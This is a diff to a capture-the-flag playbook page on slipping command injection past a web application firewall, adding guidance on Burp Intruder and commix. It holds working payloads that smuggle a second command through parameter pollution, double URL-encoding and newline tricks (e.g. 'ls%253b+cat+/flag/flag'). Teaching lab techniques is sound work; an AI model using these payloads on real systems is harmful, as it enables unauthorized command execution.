@@ -34,6 +34,12 @@ curl -s "$T/run?cmd=ls%253b+cat+/flag/flag"     # wire %253b → WAF sees %3b �
 Script: `python scripts/injection/waf_variants.py "$T/run" cmd 'ls;cat /flag/flag'` sends HPP and
 encoding variants and prints status + flag hits.
 
+Without the script: the curl lines in steps 2–3 **are** the attack (3–4 requests). To try many
+encodings at once, use **Burp Intruder** on the `cmd` value with payloads `ls%3bid`,
+`ls%253bid`, `ls%25253bid`, `ls%0aid`, … and "URL-encode these characters" **off**, then sort by
+status (200 vs 403). **commix** (`--tamper=...`) covers the "other tricks" in step 4 but not
+HPP/double encoding ([tools/commix.md](../tools/commix.md)).
+
 Seen in: `inj14` (GateKeeper: HPP `?cmd=ls&cmd=ls%3b+cat+/flag/flag` or double-encoded `%253b`).
 
 ## Why it happens
